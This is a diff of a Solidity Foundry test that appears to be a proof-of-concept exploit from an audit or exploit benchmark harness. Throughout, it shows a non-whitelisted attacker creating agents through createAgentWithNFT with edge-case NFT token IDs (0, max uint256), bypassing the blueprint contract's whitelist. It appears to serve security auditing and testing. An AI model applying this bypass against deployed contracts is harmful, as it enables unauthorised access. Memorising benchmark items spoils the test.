@@ -1,54 +1,54 @@
 // SPDX-License-Identifier: UNLICENSED
 pragma solidity ^0.8.26;
+
 import "./ExhibitHarness.sol";
 import "../MockERC721.sol";
 
 contract Exploit_201_L05_r1 is ExhibitHarness {
+    function _setupNFT(address attacker) private returns (MockERC721 nft) {
+        nft = new MockERC721();
+        blueprint.setNFTContractAddress(address(nft));
+        nft.mint(attacker, 0);
+        nft.mint(attacker, type(uint256).max);
+        nft.mint(attacker, 1);
+    }
+
+    function _createWithNFT(address attacker, bytes32 pid, uint256 tokenId) private returns (bytes32) {
+        vm.prank(attacker);
+        return blueprint.createAgentWithNFT(pid, "base64Proposal", address(0), "serverURL", tokenId);
+    }
+
     function exploit() internal override {
         _impact("token_decimals", 18);
-        _impact("cond_admin_action", 1);
 
-        uint256 pk = 0xA11CE;
-        address signer = vm.addr(pk);
-        uint256 tokenId = 1;
-        bytes32 pid = keccak256("L05-project");
-        string memory proposal = "proposal";
-        string memory serverURL = "app.crestal.network";
-        address privateWorker = address(0);
+        address attacker = vm.addr(0xB0B);
+        _setupNFT(attacker);
 
-        _setupNFT(signer, tokenId);
+        assertFalse(blueprint.isWhitelistUser(attacker), "attacker should not be whitelisted");
 
-        bytes memory sig = _sign(pk, pid, proposal, serverURL);
-        bytes memory data = abi.encodeWithSignature(
-            "createAgentWithSigWithNFT(bytes32,string,address,string,bytes,uint256)",
-            pid,
-            proposal,
-            privateWorker,
-            serverURL,
-            sig,
-            tokenId
+        bytes memory data0 = abi.encodeWithSelector(
+            bytes4(keccak256("createAgentWithNFT(bytes32,string,address,string,uint256)")),
+            bytes32(uint256(0x1001)),
+            "base64Proposal",
+            address(0),
+            "serverURL",
+            uint256(0)
         );
 
-        bool ok = _bypass("nonWhitelistedCreatesAgent", address(blueprint), data);
+        vm.prank(attacker);
+        bool ok = _bypass("nonWhitelistedCreatesAgent", address(blueprint), data0);
         assertTrue(ok, "bypass failed");
-        assertFalse(blueprint.isWhitelistUser(signer), "signer should not be whitelisted");
-        assertTrue(blueprint.getLatestDeploymentRequestID(signer) != bytes32(0), "agent not created");
-        assertEq(uint256(blueprint.nftTokenIdMap(tokenId)), 2, "nft not marked pickup");
-    }
+        assertTrue(
+            blueprint.getLatestDeploymentRequestID(attacker) != bytes32(0),
+            "tokenId 0 agent not created"
+        );
 
-    function _setupNFT(address signer, uint256 tokenId) private {
-        MockERC721 nft = new MockERC721();
-        blueprint.setNFTContractAddress(address(nft));
-        nft.mint(signer, tokenId);
-    }
+        bytes32 reqMax = _createWithNFT(attacker, bytes32(uint256(0x1002)), type(uint256).max);
+        assertTrue(reqMax != bytes32(0), "max tokenId agent not created");
 
-    function _sign(uint256 pk, bytes32 pid, string memory proposal, string memory serverURL)
-        private
-        view
-        returns (bytes memory)
-    {
-        bytes32 digest = blueprint.getRequestDeploymentDigest(pid, proposal, serverURL);
-        (uint8 v, bytes32 r, bytes32 s) = vm.sign(pk, digest);
-        return abi.encodePacked(r, s, v);
+        bytes32 reqNormal = _createWithNFT(attacker, bytes32(uint256(0x1003)), uint256(1));
+        assertTrue(reqNormal != bytes32(0), "normal tokenId agent not created");
+
+        assertFalse(blueprint.isWhitelistUser(attacker), "attacker became whitelisted");
     }
 }
